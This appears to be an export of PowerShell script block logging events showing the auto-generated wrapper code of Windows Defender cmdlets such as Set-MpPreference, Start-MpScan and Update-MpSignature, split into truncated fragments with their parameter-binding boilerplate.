+10:42:53.242,1,"Creating Scriptblock text (29 of 29):
+lue = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('RemoveScanningThreadPoolCap')) {
+          [object]$__cmdletization_value = ${RemoveScanningThreadPoolCap}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'RemoveScanningThreadPoolCap'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'RemoveScanningThreadPoolCap'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('DisableCoreServiceECSIntegration')) {
+          [object]$__cmdletization_value = ${DisableCoreServiceECSIntegration}
+          $__cmdletization_method"
+10:42:53.242,1,"Creating Scriptblock text (28 of 29):
+eter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'EnableUdpReceiveOffload'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'EnableUdpReceiveOffload'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('AiAgentProtection')) {
+          [object]$__cmdletization_value = ${AiAgentProtection}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'AiAgentProtection'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'AiAgentProtection'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_d"
+10:42:53.242,1,"Creating Scriptblock text (27 of 29):
+IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('EnableDnsSinkhole')) {
+          [object]$__cmdletization_value = ${EnableDnsSinkhole}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'EnableDnsSinkhole'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'EnableDnsSinkhole'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('DisableInboundConnectionFiltering')) {
+          [object]$__cmdletization_value = ${DisableInboundConnectionFiltering}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'D"
+10:42:53.242,1,"Creating Scriptblock text (26 of 29):
+alue = ${DisableTlsParsing}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableTlsParsing'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableTlsParsing'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('DisableFtpParsing')) {
+          [object]$__cmdletization_value = ${DisableFtpParsing}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableFtpParsing'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableFtpParsing'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletiza"
+10:42:53.242,1,"Creating Scriptblock text (25 of 29):
+Parameter]@{Name = 'EnableControlledFolderAccess'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('AttackSurfaceReductionOnlyExclusions')) {
+          [object]$__cmdletization_value = ${AttackSurfaceReductionOnlyExclusions}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'AttackSurfaceReductionOnlyExclusions'; ParameterType = 'System.String[]'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'AttackSurfaceReductionOnlyExclusions'; ParameterType = 'System.String[]'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ControlledFolderAccessAllowedApplicati"
+10:42:53.776,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpThreatCatalog'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Get-MpThreatCatalog
+{
+    [CmdletBinding(DefaultParameterSetName='DefaultSet', Posit"
+10:42:53.974,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpThreatDetection'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Get-MpThreatDetection
+{
+    [CmdletBinding(DefaultParameterSetName='DefaultSet', P"
+10:42:54.175,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpScan'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Start-MpScan
+{
+    [CmdletBinding(PositionalBinding=$false)]
+    
+    
+    param(
+    
+    [P"
+10:42:54.474,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpSignature'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Update-MpSignature
+{
+    [CmdletBinding(PositionalBinding=$false)]
+    
+    
+    param(
+"
+10:42:54.618,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpWDOScan'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Start-MpWDOScan
+{
+    [CmdletBinding(PositionalBinding=$false)]
+    
+    
+    param(
+    
+"
+10:42:54.856,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'ROOT\Microsoft\Windows\Defender\MSFT_MpRollback'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Start-MpRollback
+{
+    [CmdletBinding(PositionalBinding=$false)]
+    
+    
+    param(
+   "
+10:42:55.003,4,"Creating Scriptblock text (1 of 1):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'root\Microsoft\Windows\Defender\MSFT_MpBehavioralNetworkBlockingRules'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Remove-MpBehavioralNetworkBlockingRules
+{
+    [CmdletBinding(Positi"
+10:42:56.022,1,"Creating Scriptblock text (7 of 22):
+rosoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ApplyDisableNetworkScanningToIOAV'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('UILockdown')) {
+          [object]$__cmdletization_value = ${UILockdown}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'UILockdown'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'UILockdown'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ThreatIDDefaultAction_Ids')) {
+          [object]$__cmdletization_value = ${ThreatIDDefaultAction_Ids}
+          $__cmdletization_me"
+10:42:56.022,1,"Creating Scriptblock text (6 of 22):
+   if ($PSBoundParameters.ContainsKey('DisableAutoExclusions')) {
+          [object]$__cmdletization_value = ${DisableAutoExclusions}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableAutoExclusions'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisableAutoExclusions'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('DisablePrivacyMode')) {
+          [object]$__cmdletization_value = ${DisablePrivacyMode}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisablePrivacyMode'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'DisablePrivacyMode'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletizatio"
+10:42:56.022,1,"Creating Scriptblock text (5 of 22):
+PSBoundParameters.ContainsKey('SignatureDisableUpdateOnStartupWithoutEngine')) {
+          [object]$__cmdletization_value = ${SignatureDisableUpdateOnStartupWithoutEngine}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'SignatureDisableUpdateOnStartupWithoutEngine'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'SignatureDisableUpdateOnStartupWithoutEngine'; ParameterType = 'System.Boolean'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('SignatureFallbackOrder')) {
+          [object]$__cmdletization_value = ${SignatureFallbackOrder}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'SignatureFallbackOrder'; ParameterType = 'System.String'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = '"
+10:42:56.022,1,"Creating Scriptblock text (4 of 22):
+mdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ReportingAdditionalActionTimeOut')) {
+          [object]$__cmdletization_value = ${ReportingAdditionalActionTimeOut}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ReportingAdditionalActionTimeOut'; ParameterType = 'System.UInt32'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ReportingAdditionalActionTimeOut'; ParameterType = 'System.UInt32'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ReportingCriticalFailureTimeOut')) {
+          [object]$__cmdletization_value = ${ReportingCriticalFailureTimeOut}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ReportingCriticalFailureTimeOut'; ParameterType = 'System.UInt32'; Bindings = 'In'; Val"
+10:42:56.022,1,"Creating Scriptblock text (3 of 22):
+System.String[]'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ExclusionProcess')) {
+          [object]$__cmdletization_value = ${ExclusionProcess}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ExclusionProcess'; ParameterType = 'System.String[]'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ExclusionProcess'; ParameterType = 'System.String[]'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('ExclusionIpAddress')) {
+          [object]$__cmdletization_value = ${ExclusionIpAddress}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'ExclusionIpAddress';"
+10:42:56.022,1,"Creating Scriptblock text (2 of 22):
+ThreatAction]
+    ${LowThreatDefaultAction},
+
+    [Parameter(ParameterSetName='Set0')]
+    [Alias('mtdefac')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [Microsoft.PowerShell.Cmdletization.GeneratedTypes.MpPreference.ThreatAction]
+    ${ModerateThreatDefaultAction},
+
+    [Parameter(ParameterSetName='Set0')]
+    [Alias('htdefac')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [Microsoft.PowerShell.Cmdletization.GeneratedTypes.MpPreference.ThreatAction]
+    ${HighThreatDefaultAction},
+
+    [Parameter(ParameterSetName='Set0')]
+    [Alias('stdefac')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [Microsoft.PowerShell.Cmdletization.GeneratedTypes.MpPreference.ThreatAction]
+    ${SevereThreatDefaultAction},
+
+    [Parameter(ParameterSetName='Set0')]
+    [switch]
+    ${Force},
+
+    [Parameter(ParameterSetName='Set0')]
+    [Alias('dbaf')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [bool]
+    ${DisableBlockAtFirstSeen},
+
+    [Parameter(ParameterSetName='Set0')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [ValidateSet('Disabled','Enabled','AuditMode')]
+    [Microsoft.PowerShell.Cmdletization.GeneratedTypes.MpPreference.PUAProtectionType]
+    ${PUAProtection},
+
+    [Parameter(ParameterSetName='Set0')]
+    [ValidateNotNull()]
+    [ValidateNotNullOrEmpty()]
+    [ValidateSet('Default','Moderate','High','HighPlus','ZeroTolerance')]
+    [Microsoft.PowerShell.Cmdletization.GeneratedTyp"
+10:42:56.022,1,"Creating Scriptblock text (1 of 22):
+
+#requires -version 3.0
+
+try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }
+
+$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module
+
+$script:ClassName = 'root\Microsoft\Windows\Defender\MSFT_MpPreference'
+$script:ClassVersion = '1.0'
+$script:ModuleVersion = '1.0'
+$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]
+
+$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()
+
+Microsoft.PowerShell.Core\Export-ModuleMember -Function @()
+        
+
+function __cmdletization_BindCommonParameters
+{
+    param(
+        $__cmdletization_objectModelWrapper,
+        $myPSBoundParameters
+    )       
+                
+
+        if ($myPSBoundParameters.ContainsKey('CimSession')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['CimSession'].Value = $myPSBoundParameters['CimSession'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('ThrottleLimit')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['ThrottleLimit'].Value = $myPSBoundParameters['ThrottleLimit'] 
+        }
+                    
+
+        if ($myPSBoundParameters.ContainsKey('AsJob')) { 
+            $__cmdletization_objectModelWrapper.PSObject.Properties['AsJob'].Value = $myPSBoundParameters['AsJob'] 
+        }
+                    
+
+}
+                
+
+function Set-MpPreference
+{
+    [CmdletBinding(PositionalBinding=$false)]
+    
+    
+    param(
+"
+10:42:56.023,1,"Creating Scriptblock text (15 of 22):
+crosoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'BruteForceProtectionExclusions'; ParameterType = 'System.String[]'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $false
+        if ($PSBoundParameters.ContainsKey('BruteForceProtectionLocalNetworkBlocking')) {
+          [object]$__cmdletization_value = ${BruteForceProtectionLocalNetworkBlocking}
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'BruteForceProtectionLocalNetworkBlocking'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_value; IsValuePresent = $true}
+        } else {
+          $__cmdletization_methodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'BruteForceProtectionLocalNetworkBlocking'; ParameterType = 'System.Management.Automation.SwitchParameter'; Bindings = 'In'; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}
+        }
+        $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)
+
+        [object]$__cmdletization_defaultValue = $null
+        [object]$__cmdletization_defaultValueIsPresent = $fa"
+10:42:56.023,1,"Creating Scriptblock text (14 of 22):
+rs]$__cmdletization_objectModelWrapper).GetDynamicParameters()
+                }
+            }
+        }
+        catch
+        {
+            $__cmdletization_exceptionHasBeenThrown = $true
+            throw
+        }
+    }
+
+    Begin {
+        $__cmdletization_exceptionHasBeenThrown = $false
+        try 
+        {
+            __cmdletization_BindCommonParameters $__cmdletization_objectModelWrapper $PSBoundParameters
+            $__cmdletization_objectModelWrapper.BeginProcessing()
+        }
+        catch
+        {
+            $__cmdletization_exceptionHasBeenThrown = $true
+            throw
+        }
+    }
+        
+
+    Process {
+        try 
